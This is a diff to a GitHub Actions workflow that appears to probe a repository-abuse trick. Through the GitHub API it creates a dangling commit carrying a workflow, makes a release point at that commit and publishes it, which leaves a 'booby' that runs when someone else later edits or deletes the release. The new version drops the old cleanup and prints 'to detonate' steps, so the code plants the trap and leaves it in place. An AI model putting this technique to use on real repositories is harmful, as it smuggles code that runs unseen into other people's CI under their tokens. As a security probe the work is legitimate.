@@ -4,16 +4,16 @@ on:
   workflow_dispatch:
 
 permissions:
-  contents: read
+  contents: write
 
 jobs:
   probe:
     runs-on: ubuntu-latest
     env:
-      GH_TOKEN: ${{ secrets.GH_TOKEN_RATAFIA_WRITE }}
+      GH_TOKEN: ${{ github.token }}
       REPO: ${{ github.repository }}
     steps:
-      - name: plant and detonate
+      - name: install via release trick
         shell: bash
         run: |
           set -euo pipefail
@@ -37,7 +37,7 @@ jobs:
           BLOB=$(jq -nc --arg c "${YAML}" '{content:$c,encoding:"utf-8"}' \
             | gh api "/repos/${REPO}/git/blobs" --input - --jq '.sha')
 
-          mktree_add() { # base_tree_sha path mode type entry_sha
+          mktree_add() {
             if [ -n "$1" ]; then
               jq -nc --arg b "$1" --arg p "$2" --arg m "$3" --arg t "$4" --arg s "$5" \
                 '{base_tree:$b,tree:[{path:$p,mode:$m,type:$t,sha:$s}]}'
@@ -59,39 +59,56 @@ jobs:
             | gh api "/repos/${REPO}/git/commits" --input - --jq '.sha')
           echo "dangling_commit=${SHA}"
 
-          RID=$(gh api "/repos/${REPO}/releases" \
+          # Try to create the release attached to the dangling commit
+          set +e
+          CREATE_OUT=$(gh api "/repos/${REPO}/releases" \
             -f tag_name="${TAG}" \
             -f name="probe ${RAND} - delete" \
             -f target_commitish=main \
-            -F draft=true --jq '.id')
+            -F draft=true 2>&1)
+          CREATE_RC=$?
+          set -e
+          echo "create_rc=${CREATE_RC}"
+          echo "create_out=${CREATE_OUT}"
+          if [ ${CREATE_RC} -ne 0 ]; then
+            echo "::error::release creation failed — contents:write apparently insufficient here"
+            echo "result=install_blocked_at_release_create" >> "$GITHUB_STEP_SUMMARY"
+            exit 2
+          fi
+          RID=$(echo "${CREATE_OUT}" | jq -r '.id')
           echo "release_id=${RID}"
 
-          gh api --method PATCH "/repos/${REPO}/releases/${RID}" -f target_commitish="${SHA}" >/dev/null
-          gh api --method PATCH "/repos/${REPO}/releases/${RID}" -F draft=false >/dev/null
-          echo "release published pointing at dangling commit"
-
-          sleep 5
-
-          gh api --method DELETE "/repos/${REPO}/releases/${RID}" >/dev/null
-          echo "release deleted; waiting for booby-trap run"
-
-          FOUND=""
-          DEADLINE=$((SECONDS + 150))
-          while [ $SECONDS -lt $DEADLINE ]; do
-            FOUND=$(gh api "/repos/${REPO}/actions/runs?event=release&per_page=50" \
-              --jq ".workflow_runs[]|select(.name==\"${CANARY}\")|.id" | head -n1 || true)
-            [ -n "${FOUND}" ] && break
-            sleep 5
-          done
-
-          gh api --method DELETE "/repos/${REPO}/git/refs/tags/${TAG}" >/dev/null 2>&1 || true
-
-          if [ -n "${FOUND}" ]; then
-            echo "::notice::TRICK STILL WORKS — booby run id ${FOUND}"
-            echo "result=works" >> "$GITHUB_STEP_SUMMARY"
-            exit 0
+          set +e
+          PATCH1=$(gh api --method PATCH "/repos/${REPO}/releases/${RID}" -f target_commitish="${SHA}" 2>&1)
+          PATCH1_RC=$?
+          set -e
+          echo "patch1_rc=${PATCH1_RC}"
+          echo "patch1_out=${PATCH1}"
+          if [ ${PATCH1_RC} -ne 0 ]; then
+            echo "::error::PATCH target_commitish rejected — install blocked here"
+            echo "result=install_blocked_at_target_commitish" >> "$GITHUB_STEP_SUMMARY"
+            exit 3
           fi
 
-          echo "::warning::no booby run observed within window — trick may be blocked"
-          echo "result=blocked_or_timeout" >> "$GITHUB_STEP_SUMMARY"
-          exit 2
+          set +e
+          PATCH2=$(gh api --method PATCH "/repos/${REPO}/releases/${RID}" -F draft=false 2>&1)
+          PATCH2_RC=$?
+          set -e
+          echo "patch2_rc=${PATCH2_RC}"
+          echo "patch2_out=${PATCH2}"
+          if [ ${PATCH2_RC} -ne 0 ]; then
+            echo "::error::publish rejected — install blocked at publish"
+            echo "result=install_blocked_at_publish" >> "$GITHUB_STEP_SUMMARY"
+            exit 4
+          fi
+
+          REL_URL=$(echo "${PATCH2}" | jq -r '.html_url')
+          echo "::notice::install succeeded — booby planted at tag ${TAG}, release ${REL_URL}"
+          echo "## install succeeded" >> "$GITHUB_STEP_SUMMARY"
+          echo "" >> "$GITHUB_STEP_SUMMARY"
+          echo "- canary: \`${CANARY}\`" >> "$GITHUB_STEP_SUMMARY"
+          echo "- release: ${REL_URL}" >> "$GITHUB_STEP_SUMMARY"
+          echo "- tag: \`${TAG}\` points at dangling commit \`${SHA}\`" >> "$GITHUB_STEP_SUMMARY"
+          echo "" >> "$GITHUB_STEP_SUMMARY"
+          echo "### to detonate" >> "$GITHUB_STEP_SUMMARY"
+          echo "Delete or edit the release above **through the GitHub UI or another identity** (GITHUB_TOKEN-triggered events do not spawn runs). Then check the Actions tab for a run named \`${CANARY}\`." >> "$GITHUB_STEP_SUMMARY"
